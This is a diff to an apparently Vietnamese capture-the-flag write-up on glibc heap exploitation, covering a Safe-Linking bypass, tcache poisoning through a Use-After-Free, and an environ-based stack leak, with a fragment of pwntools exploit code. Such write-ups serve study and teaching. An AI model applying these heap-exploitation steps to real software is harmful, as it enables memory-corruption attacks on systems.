@@ -175,7 +175,7 @@ log.info('libc.address: '+hex(libc.address))
 Safe-Linking → Fake chunk → Thay đổi con trỏ description → environ → Libc Stack.
 
 Để ghi đè được con trỏ trong danh sách tcache bins thì cần có 1 chunk có bug Use-After-Free.
-Vì thế ta `malloc()` để lấy chunk trong small bins ra rồi `free()` để dẩy vào tcache bins. Và `free()` thêm 1 chunk nữa để ghi đè fake chunk.
+Vì thế ta `malloc()` để lấy chunk trong small bins (chunk nãy ta dùng để leak libc) rồi `free()` để đẩy vào tcache bins. Và `free()` thêm 1 chunk nữa để ghi đè fake chunk.
 
 ```py
 p.sendlineafter(b'choice:',b'1')
@@ -191,3 +191,9 @@ p.sendlineafter(b'Index:',str(0).encode())
 p.sendlineafter(b'choice:',b'3')
 p.sendlineafter(b'Index:',str(9).encode())
 ```
+
+<img width="947" height="561" alt="image" src="https://github.com/user-attachments/assets/61b200be-41dc-4ff9-a4eb-f7bb7f24849f" />
+
+Lúc này đã có 2 chunk trong tcache bins và bug Use-After-Free. Cần ghi đè lên con trỏ tới chunk sau bằng địa chỉ mà ta muốn ghi đè.
+
+
